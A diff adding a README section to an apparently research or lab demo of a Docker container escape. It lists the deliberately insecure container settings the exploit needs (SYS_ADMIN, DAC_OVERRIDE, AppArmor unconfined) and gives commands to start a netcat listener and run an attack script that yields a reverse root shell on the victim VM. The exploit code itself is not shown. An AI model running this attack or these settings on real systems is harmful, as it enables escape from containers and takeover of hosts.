@@ -100,5 +100,47 @@ Once the setup is completed, it is possible to test that everything is working b
 ssh 192.168.58.2 -l root -p 2222 -i ansible/roles/ssh.configure/files/vm_user_ssh_key -o IdentitiesOnly=yes
 ```
 
+![Screenshot of Alpine Docker container login](assets/images/alpine.png)
+
+### Notes
+
+* In order to ensure that the MWE is indeed minimal, the VM runs Debian GNU/Linux with cgroups v1, and the container environment runs a default Docker installation.
+* The container image is a minimal Alpine with openssh-server installed and configured.
+* The container runs with the following capabilities
+```bash
+ docker run -d --rm --cap-drop=ALL --cap-add=NET_BIND_SERVICE --cap-add=SYS_CHROOT --cap-add=SETUID --cap-add=SETGID --cap-add=SYS_ADMIN --cap-add=DAC_OVERRIDE --security-opt apparmor=unconfined
+```
+Importantly, `--cap-drop=ALL` drops all capabilities, while the following capabilities are added in order for ssh to be allowed to work
+```bash
+  --cap-add=NET_BIND_SERVICE --cap-add=SYS_CHROOT --cap-add=SETUID --cap-add=SETGID
+```
+
+Lastly, in order for the exploit to work, the following capabilities must be enabled, and `seccomp` must be disabled
+```bash
+   --cap-add=SYS_ADMIN --cap-add=DAC_OVERRIDE --security-opt apparmor=unconfined
+```
 
 ## Running the attack
+
+In order to run the attack, a reverse shell should be started on any IP reachable by the vulnerable container. The attack should work also if a proper public IP is provided.
+```bash
+nc -nlvp 4321
+```
+
+![Listener waiting for connection from the reverse shell](assets/images/listener.png)
+
+To run the attack, simply pick the IP the reverse shell can connect to, as well as the port the listener is waiting connections on
+```bash
+./run_attack.sh $IP 4321
+```
+The attack script will first gather and print reconnaissance data, ensuring that the conditions for the exploit are met. The script will prompt for a `become password`. This is the sudo password of the user launching the attack from the ansible controller. The sudo password is required to run `capsh` and decode system capabilities as part of reconnaissance.
+
+![Attack script reconnaisance phase](assets/images/reconnaissance.png)
+
+If the exploration phase is successful, the script continues to perform the attack:
+
+![Attack script performing the attack](assets/images/attack+cleanup.png)
+
+Finally, if all worked as expected, the listener should have captured a reverse root shell on the victim VM!
+
+![Attack successful](assets/images/success.png)
